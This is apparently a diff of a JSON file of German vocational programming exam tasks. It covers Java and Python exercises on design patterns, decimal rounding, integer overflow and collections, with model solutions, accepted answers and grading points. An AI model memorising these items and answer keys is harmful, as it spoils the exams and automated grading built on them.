+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie in Java eine Klasse ZahlungsFabrik mit der Methode erzeuge(art). Verwenden Sie für die Zahlungsart einen Aufzählungstyp und behandeln Sie unbekannte Arten."
+      ],
+      "punkte": 8,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 16
+      },
+      "loesung": [
+       "public enum Zahlungsart { KARTE, RECHNUNG, GUTSCHEIN, LASTSCHRIFT }",
+       "public class ZahlungsFabrik {",
+       "  private final GutscheinDienst gutscheinDienst;",
+       "  public ZahlungsFabrik(GutscheinDienst gutscheinDienst) { this.gutscheinDienst = gutscheinDienst; }",
+       "  public Zahlung erzeuge(Zahlungsart art) {",
+       "    switch (art) {",
+       "      case KARTE: return new Kartenzahlung(new BigDecimal(\"1.8\"));",
+       "      case RECHNUNG: return new Rechnungskauf(true);",
+       "      case GUTSCHEIN: return new Gutscheinzahlung(gutscheinDienst);",
+       "      case LASTSCHRIFT: return new Lastschrift();",
+       "      default: throw new IllegalArgumentException(\"Unbekannte Zahlungsart: \" + art);",
+       "    }",
+       "  }",
+       "}",
+       "Der Aufzählungstyp verhindert Tippfehler in Zeichenketten, der Compiler prüft die Werte.",
+       "Eine Eingabe als Text wird einmal mit Zahlungsart.valueOf umgewandelt, ein ungültiger Text löst dort eine Ausnahme aus."
+      ],
+      "hinweise": [
+       {
+        "text": "Aufzählungstyp mit allen vier Zahlungsarten",
+        "punkte": 2
+       },
+       {
+        "text": "erzeuge liefert den Typ Zahlung, je Art das passende Objekt",
+        "punkte": 3
+       },
+       {
+        "text": "Lastschrift ergänzt",
+        "punkte": 1
+       },
+       {
+        "text": "unbekannte Art löst eine Ausnahme aus",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "da",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie die Gebühr für eine Bestellung über 86,40 € bei Kartenzahlung, kaufmännisch gerundet auf Cent."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 1.56,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "86,40 € · 0,018 = 1,5552 €, gerundet 1,56 €"
+      ],
+      "hinweise": [
+       {
+        "text": "86,40 € · 0,018 = 1,5552 €",
+        "punkte": 1
+       },
+       {
+        "text": "kaufmännisch auf 1,56 € gerundet",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "db",
+      "operator": "ergaenzen",
+      "text": [
+       "Ergänzen Sie die Gebühren der drei übrigen Zahlungsarten für dieselbe Bestellung."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zahlungsart",
+        "Gebühr"
+       ],
+       "zeilen": [
+        [
+         "Rechnung",
+         {
+          "loesung": [
+           "1,50 €",
+           "1,50",
+           "1.50",
+           "1,5 €",
+           "1,5"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Gutschein",
+         {
+          "loesung": [
+           "0,00 €",
+           "0,00",
+           "0",
+           "0 €",
+           "0.00"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Lastschrift",
+         {
+          "loesung": [
+           "0,35 €",
+           "0,35",
+           "0.35"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Rechnung: 1,50 €",
+       "Gutschein: 0,00 €",
+       "Lastschrift: 0,35 €"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u170",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 170,
+   "firma": "Hausarztpraxis Dr. Albers",
+   "ausgangssituation": [
+    "Die Hausarztpraxis Dr. Albers übernimmt Messwerte automatisch in die Praxissoftware. Neue Geräte liefern die Werte über das Interface Messquelle (Anlage 1).",
+    "Ein älteres Gerät soll weiter genutzt werden. Seine Herstellerbibliothek bietet nur die Klasse AltGeraet (Anlage 1). Die Bibliothek darf nicht verändert werden. Das Gerät liefert bei einer Störung den Text \"ERR\"."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Interface der Praxissoftware und Herstellerbibliothek (Java)",
+     "zeilen": [
+      "public interface Messquelle {",
+      "  Messwert lies(); // Messwert(int systolisch, int diastolisch, int puls)",
+      "}",
+      "",
+      "public class AltGeraet {",
+      "  public String abfrage(); // liefert z. B. \"SYS=138;DIA=86;PUL=72\"",
+      "}"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Altes Blutdruckmessgerät per Adapter anbinden",
+    "punkte": 22,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, welches Entwurfsmuster hier passt."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Muster Adapter: Der Adapter übersetzt die Textantwort in ein Messwert-Objekt, ohne die Bibliothek oder die Praxissoftware zu ändern."
+      ],
+      "hinweise": [
+       {
+        "text": "Adapter-Muster gewählt",
+        "punkte": 1
+       },
+       {
+        "text": "übersetzt die Textantwort in ein Messwert-Objekt, ohne Bibliothek oder Praxissoftware zu ändern",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "ergaenzen",
+      "text": [
+       "Ergänzen Sie für diesen Fall, welche Klasse welche Rolle des Musters übernimmt."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Rolle",
+        "Klasse oder Interface"
+       ],
+       "zeilen": [
+        [
+         "Ziel (Target)",
+         {
+          "loesung": [
+           "Messquelle",
+           "Interface Messquelle"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Adaptierter (Adaptee)",
+         {
+          "loesung": [
+           "AltGeraet",
+           "Klasse AltGeraet"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Adapter",
+         {
+          "loesung": [
+           "AltGeraetAdapter",
+           "Klasse AltGeraetAdapter"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Ziel (Target): das Interface Messquelle, das die Praxissoftware erwartet.",
+       "Adaptierter (Adaptee): die Klasse AltGeraet mit der unpassenden Methode abfrage().",
+       "Adapter: die neue Klasse AltGeraetAdapter, die Messquelle implementiert und intern AltGeraet nutzt."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie die Klasse AltGeraetAdapter in Java. Bei \"ERR\" oder fehlenden Teilen soll eine eigene geprüfte Ausnahme MessFehler geworfen werden."
+      ],
+      "punkte": 10,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 20
+      },
+      "loesung": [
+       "public class AltGeraetAdapter implements Messquelle {",
+       "  private final AltGeraet geraet;",
+       "  public AltGeraetAdapter(AltGeraet geraet) { this.geraet = geraet; }",
+       "  @Override public Messwert lies() throws MessFehler {",
+       "    String antwort = geraet.abfrage();",
+       "    if (antwort == null || antwort.equals(\"ERR\")) throw new MessFehler(\"Gerätestörung\");",
+       "    Map<String, Integer> werte = new HashMap<>();",
+       "    for (String teil : antwort.split(\";\")) {",
+       "      String[] kv = teil.split(\"=\");",
+       "      if (kv.length != 2) continue;",
+       "      try { werte.put(kv[0].trim(), Integer.parseInt(kv[1].trim())); }",
+       "      catch (NumberFormatException e) { throw new MessFehler(\"Kein Zahlenwert: \" + teil); }",
+       "    }",
+       "    if (!werte.keySet().containsAll(List.of(\"SYS\", \"DIA\", \"PUL\"))) throw new MessFehler(\"Wert fehlt: \" + antwort);",
+       "    return new Messwert(werte.get(\"SYS\"), werte.get(\"DIA\"), werte.get(\"PUL\"));",
+       "  }",
+       "}",
+       "public class MessFehler extends Exception {",
+       "  public MessFehler(String text) { super(text); }",
+       "}",
+       "MessFehler erbt von Exception und nicht von RuntimeException, ist also eine geprüfte Ausnahme.",
+       "Damit lies() eine geprüfte Ausnahme werfen darf, muss das Interface Messquelle die Klausel throws MessFehler erhalten.",
+       "Die Auswertung über eine Map macht den Adapter unabhängig von der Reihenfolge der Teile."
+      ],
+      "hinweise": [
+       {
+        "text": "implementiert Messquelle und hält ein AltGeraet",
+        "punkte": 2
+       },
+       {
+        "text": "ERR und null führen zu MessFehler",
+        "punkte": 2
+       },
+       {
+        "text": "Antwort in Teile zerlegt, Werte unabhängig von der Reihenfolge gelesen",
+        "punkte": 3
+       },
+       {
+        "text": "fehlender Wert führt zu MessFehler",
+        "punkte": 1
+       },
+       {
+        "text": "MessFehler erbt von Exception (geprüft), throws MessFehler im Interface",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie das Ergebnis Ihres Adapters für die drei Antworten des Geräts. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 6,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Antwort des Geräts",
+        "Ergebnis"
+       ],
+       "zeilen": [
+        [
+         "SYS=138;DIA=86;PUL=72",
+         {
+          "loesung": [
+           "Messwert(138, 86, 72)",
+           "Messwert(138,86,72)",
+           "138, 86, 72"
+          ],
+          "punkte": 2
+         }
+        ],
+        [
+         "DIA=80;SYS=121;PUL=64",
+         {
+          "loesung": [
+           "Messwert(121, 80, 64)",
+           "Messwert(121,80,64)",
+           "121, 80, 64"
+          ],
+          "punkte": 2
+         }
+        ],
+        [
+         "SYS=140;PUL=70",
+         {
+          "loesung": [
+           "MessFehler",
+           "Ausnahme MessFehler",
+           "MessFehler, DIA fehlt"
+          ],
+          "punkte": 2
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "\"SYS=138;DIA=86;PUL=72\" ergibt Messwert(138, 86, 72).",
+       "\"DIA=80;SYS=121;PUL=64\" ergibt Messwert(121, 80, 64), die Reihenfolge spielt keine Rolle.",
+       "\"SYS=140;PUL=70\" löst MessFehler aus, weil DIA fehlt."
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u171",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 171,
+   "firma": "RV Kettlerwasser",
+   "ausgangssituation": [
+    "Der Ruderverein RV Kettlerwasser rechnet Beiträge mit einem Python-Skript ab (Anlage 1). Mitglieder melden, dass einzelne Beträge um einen Cent zu niedrig sind.",
+    "Die Satzung schreibt vor: Beträge werden kaufmännisch auf volle Cent gerundet (ab 0,5 Cent aufrunden)."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Ausschnitt aus dem Skript (Python)",
+     "zeilen": [
+      "def rabattbetrag(beitrag, prozent):",
+      "  return round(beitrag * prozent / 100, 2)",
+      "print(rabattbetrag(10.70, 25))",
+      "summe = 0.0",
+      "for i in range(10):",
+      "  summe += 0.1",
+      "print(summe, summe == 1.0)"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Rabatte in der Beitragsverwaltung richtig runden",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie die beiden Ausgabezeilen des Skripts. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Ausgabe"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "2.67"
+          ],
+          "punkte": 2
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "0.9999999999999999 False"
+          ],
+          "punkte": 2
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Zeile 1: 2.67",
+       "Zeile 2: 0.9999999999999999 False"
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, warum die Werte nicht den Erwartungen entsprechen."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Der Typ float speichert Zahlen binär, 10,70 · 25 / 100 ergibt den Wert 2,675, der intern knapp darunter liegt.",
+       "round rundet deshalb auf 2,67 ab, außerdem rundet round in Python bei exakter Hälfte zur geraden Ziffer.",
+       "Der Wert 0,1 ist binär nicht exakt darstellbar, die zehn kleinen Fehler addieren sich zu 0,9999999999999999.",
+       "Gleitkommazahlen dürfen deshalb nicht mit == verglichen werden und eignen sich nicht für Geldbeträge."
+      ],
+      "hinweise": [
+       {
+        "text": "float binär: 2,675 liegt intern knapp darunter, round rundet ab (bei exakter Hälfte zur geraden Ziffer)",
+        "punkte": 2
+       },
+       {
+        "text": "0,1 binär nicht exakt, zehn Fehler addieren sich; Gleitkomma nie mit == vergleichen, ungeeignet für Geld",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie die Funktion rabattbetrag neu, sodass sie mit dem Datentyp Decimal arbeitet und kaufmännisch rundet."
+      ],
+      "punkte": 6,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "from decimal import Decimal, ROUND_HALF_UP",
+       "def rabattbetrag(beitrag: str, prozent: int) -> Decimal:",
+       "  wert = Decimal(beitrag) * Decimal(prozent) / Decimal(100)",
+       "  return wert.quantize(Decimal(\"0.01\"), rounding=ROUND_HALF_UP)",
+       "ROUND_HALF_UP entspricht der kaufmännischen Rundung aus der Satzung."
+      ],
+      "hinweise": [
+       {
+        "text": "Rechnung mit Decimal",
+        "punkte": 2
+       },
+       {
+        "text": "quantize auf 0,01 mit ROUND_HALF_UP",
+        "punkte": 2
+       },
+       {
+        "text": "Beitrag als Text übergeben, Ergebnis vom Typ Decimal",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, worauf bei der Erzeugung der Decimal-Werte zu achten ist."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Decimal-Werte werden aus Zeichenketten oder ganzen Zahlen erzeugt, zum Beispiel Decimal(\"10.70\").",
+       "Decimal(10.70) aus einem float würde den Binärfehler übernehmen."
+      ],
+      "hinweise": [
+       {
+        "text": "aus Zeichenketten oder ganzen Zahlen erzeugen, z. B. Decimal(\"10.70\")",
+        "punkte": 2
+       },
+       {
+        "text": "Decimal(10.70) aus float übernimmt den Binärfehler",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "ea",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie mit Ihrer neuen Funktion den zu zahlenden Beitrag für 10,70 € bei 25 % Rabatt."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 8.02,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "10,70 € · 25 / 100 = 2,675 €, gerundet 2,68 €, zu zahlen 10,70 € − 2,68 € = 8,02 €"
+      ],
+      "hinweise": [
+       {
+        "text": "Rabatt 2,675 € kaufmännisch auf 2,68 € gerundet",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "eb",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie ebenso den zu zahlenden Beitrag für 48,50 € bei 15 % Rabatt."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 41.22,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "48,50 € · 15 / 100 = 7,275 €, gerundet 7,28 €, zu zahlen 48,50 € − 7,28 € = 41,22 €"
+      ],
+      "hinweise": [
+       {
+        "text": "Rabatt 7,275 € kaufmännisch auf 7,28 € gerundet",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u172",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 172,
+   "firma": "Umweltlabor Dr. Feldkamp",
+   "ausgangssituation": [
+    "Das Umweltlabor Dr. Feldkamp misst mit einem Durchflussgerät die Laufzeit von Proben. Die Java-Steuerung zählt die Zeit seit Messbeginn in Mikrosekunden in einer Variablen vom Typ int (32 Bit, mit Vorzeichen).",
+    "Bei langen Messreihen erscheinen plötzlich negative Laufzeiten. Ein Kollege testet den Code aus Anlage 1."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Testcode (Java)",
+     "zeilen": [
+      "int t = 2_147_483_000;",
+      "t = t + 1_000;",
+      "System.out.println(t);",
+      "long u = 2_147_483_000 + 1_000;",
+      "System.out.println(u);",
+      "long v = 2_147_483_000L + 1_000;",
+      "System.out.println(v);"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Ganzzahlüberlauf im Zeitstempel eines Analyselabors",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "aa",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie den größten Wert des Typs int."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "",
+       "ergebnis": 2147483647,
+       "toleranz": 0,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "int reicht von −2 147 483 648 bis 2 147 483 647 (2 hoch 31 minus 1)."
+      ],
+      "hinweise": [
+       {
+        "text": "2 hoch 31 minus 1",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "ab",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie, nach wie vielen Minuten Messzeit der Zähler überläuft (auf zwei Nachkommastellen)."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "min",
+       "ergebnis": 35.79,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "2 147 483 647 µs = 2 147,483647 s = 35,79 min",
+       "35 Minuten und 0,79 · 60 s, also etwa 35 min 47 s",
+       "Nach knapp 36 Minuten springt der Zähler auf den kleinsten negativen Wert."
+      ],
+      "hinweise": [
+       {
+        "text": "Umrechnung µs in s (2 147,483647 s)",
+        "punkte": 1
+       },
+       {
+        "text": "Umrechnung in Minuten und Deutung: etwa 35 min 47 s",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie die drei Ausgaben des Testcodes. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Ausgabe"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "-2147483296"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "-2147483296"
+          ],
+          "punkte": 2
+         }
+        ],
+        [
+         "3",
+         {
+          "loesung": [
+           "2147484000"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Zeile 1: −2147483296",
+       "Zeile 2: −2147483296",
+       "Zeile 3: 2147484000"
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die zweite und die dritte Ausgabe."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Zeile 1: 2 147 484 000 passt nicht in int, das Ergebnis läuft über und wird um 2 hoch 32 kleiner.",
+       "Zeile 2: Beide Literale sind int, die Addition läuft deshalb schon in int über, erst danach wird das falsche Ergebnis nach long erweitert.",
+       "Zeile 3: Durch das L ist ein Summand long, die Addition rechnet in 64 Bit und liefert den richtigen Wert."
+      ],
+      "hinweise": [
+       {
+        "text": "Zeile 2: beide Literale int, Addition läuft in int über, erst danach Erweiterung nach long",
+        "punkte": 2
+       },
+       {
+        "text": "Zeile 3: durch L ist ein Summand long, Rechnung in 64 Bit",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "berechnen",
+      "text": [
+       "Sie wählen den Datentyp long (64 Bit, größter Wert 9 223 372 036 854 775 807). Berechnen Sie die neue Grenze in Jahren (Jahr mit 365 Tagen)."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "Jahre",
+       "ergebnis": 292471,
+       "toleranz": 1,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "9 223 372 036 854 775 807 µs / 1 000 000 / 3 600 / 24 / 365 = etwa 292 471 Jahre",
+       "Alternativ die Zeit mit System.nanoTime() oder einem Duration-Objekt führen."
+      ],
+      "hinweise": [
+       {
+        "text": "Umrechnung µs in s, h, Tage",
+        "punkte": 1
+       },
+       {
+        "text": "Teilung durch 365 Tage",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, wie ein Überlauf künftig sicher erkannt wird."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Für eine sichere Erkennung wird mit Math.addExact gerechnet, das bei Überlauf eine ArithmeticException wirft.",
+       "Im Unit-Test wird ein Wert knapp unter der Grenze geprüft, damit der Fehler nicht wieder auftritt."
+      ],
+      "hinweise": [
+       {
+        "text": "Rechnen mit Math.addExact, wirft bei Überlauf ArithmeticException",
+        "punkte": 2
+       },
+       {
+        "text": "Unit-Test mit Wert knapp unter der Grenze",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u173",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 173,
+   "firma": "Gesamtschule am Mühlbach",
+   "ausgangssituation": [
+    "Die Gesamtschule am Mühlbach erfasst Wahlen für Arbeitsgemeinschaften. Ein Python-Skript wertet die Daten aus dem Webformular aus (Anlage 1). Doppelte Einträge entstehen, wenn Schüler zweimal auf Senden klicken.",
+    "Für das nächste Halbjahr sollen zusätzlich umgesetzt werden: (1) eine Warteliste je Kurs, die in der Reihenfolge der Anmeldung abgearbeitet wird, (2) die schnelle Prüfung, ob eine Schülernummer bereits erfasst ist, (3) die Zuordnung jedes Kurses zu seinen Teilnehmern ohne Doppelte."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Auswertungsskript (Python)",
+     "zeilen": [
+      "wahlen = [(\"Lea\", \"Robotik\"), (\"Tom\", \"Chor\"), (\"Lea\", \"Theater\"),",
+      "          (\"Mia\", \"Robotik\"), (\"Tom\", \"Chor\"), (\"Mia\", \"Schach\")]",
+      "kursliste = [k for _, k in wahlen]",
+      "kursmenge = {k for _, k in wahlen}",
+      "eindeutig = set(wahlen)",
+      "zaehler = {}",
+      "for _, k in eindeutig:",
+      "  zaehler[k] = zaehler.get(k, 0) + 1",
+      "print(len(kursliste), len(kursmenge), len(eindeutig))",
+      "print(sorted(zaehler.items()))"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Kurswahl mit Liste, Menge und Map auswerten",
+    "punkte": 26,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie die beiden Ausgabezeilen des Skripts. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Ausgabe"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "6 4 5"
+          ],
+          "punkte": 2
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "[('Chor', 1), ('Robotik', 2), ('Schach', 1), ('Theater', 1)]"
+          ],
+          "punkte": 2
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Zeile 1: 6 4 5",
+       "Zeile 2: [('Chor', 1), ('Robotik', 2), ('Schach', 1), ('Theater', 1)]"
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie an diesem Beispiel die Unterschiede zwischen Liste und Menge."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Die Liste behält alle 6 Einträge mit Reihenfolge und Doppelten.",
+       "Die Menge kursmenge enthält jeden Kurs nur einmal, also Robotik, Chor, Theater und Schach.",
+       "Die Menge der Paare entfernt die doppelte Wahl von Tom für Chor, es bleiben 5.",
+       "Mengen haben keine feste Reihenfolge, deshalb wird für die Ausgabe sortiert."
+      ],
+      "hinweise": [
+       {
+        "text": "Liste behält alle 6 Einträge mit Reihenfolge und Doppelten",
+        "punkte": 2
+       },
+       {
+        "text": "Menge enthält jedes Element einmal (4 Kurse, 5 Paare), ohne feste Reihenfolge",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "begruenden",
+      "text": [
+       "Wählen Sie für die Anforderungen (1) und (2) jeweils eine geeignete Collection und begründen Sie Ihre Wahl mit Eigenschaften und Laufzeit."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "(1) Warteschlange (Queue, in Python collections.deque, in Java ArrayDeque): FIFO, Einfügen hinten und Entnehmen vorne in O(1).",
+       "(2) Menge (set, HashSet): enthält jede Nummer einmal, die Prüfung mit in bzw. contains dauert im Mittel O(1) statt O(n) bei einer Liste."
+      ],
+      "hinweise": [
+       {
+        "text": "(1) Warteschlange (Queue, deque, ArrayDeque)",
+        "punkte": 1
+       },
+       {
+        "text": "FIFO, Einfügen hinten und Entnehmen vorne in O(1)",
+        "punkte": 2
+       },
+       {
+        "text": "(2) Menge (set, HashSet)",
+        "punkte": 1
+       },
+       {
+        "text": "jede Nummer einmal, Prüfung im Mittel O(1) statt O(n) bei einer Liste",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "begruenden",
+      "text": [
+       "Wählen Sie für die Anforderung (3) eine geeignete Collection und begründen Sie Ihre Wahl."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "(3) Map von Kurs auf Menge (dict[str, set[str]], Map<String, Set<String>>): schneller Zugriff über den Kursnamen, die Menge verhindert doppelte Teilnehmer."
+      ],
+      "hinweise": [
+       {
+        "text": "Map von Kurs auf Menge (dict[str, set[str]], Map<String, Set<String>>)",
+        "punkte": 1
+       },
+       {
+        "text": "schneller Zugriff über den Kursnamen, Menge verhindert doppelte Teilnehmer",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "ea",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie eine Funktion belegen(belegung, schueler, kurs), die einen Schüler einträgt, wenn er noch nicht im Kurs ist und der Kurs weniger als 3 Teilnehmer hat, und True oder False zurückgibt."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 8
+      },
+      "loesung": [
+       "def belegen(belegung, schueler, kurs):",
+       "  teilnehmer = belegung.setdefault(kurs, set())",
+       "  if schueler in teilnehmer or len(teilnehmer) >= 3:",
+       "    return False",
+       "  teilnehmer.add(schueler)",
+       "  return True"
+      ],
+      "hinweise": [
+       {
+        "text": "Kurs bei Bedarf mit leerer Menge anlegen",
+        "punkte": 1
+       },
+       {
+        "text": "Abbruch mit False, wenn schon eingetragen oder 3 Teilnehmer",
+        "punkte": 2
+       },
+       {
+        "text": "eintragen und True zurückgeben",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "eb",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie ausgehend von einer leeren Belegung die Rückgaben Ihrer Funktion für diese Aufrufe in Robotik. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Aufruf",
+        "Rückgabe"
+       ],
+       "zeilen": [
+        [
+         "Lea",
+         {
+          "loesung": [
+           "True"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Tom",
+         {
+          "loesung": [
+           "True"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Mia",
+         {
+          "loesung": [
+           "True"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Ben",
+         {
+          "loesung": [
+           "False"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Lea erneut",
+         {
+          "loesung": [
+           "False"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Lea: True, Tom: True, Mia: True (Kurs hat jetzt 3 Teilnehmer)",
+       "Ben: False, weil der Kurs voll ist",
+       "Lea erneut: False, weil sie bereits eingetragen ist"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u174",
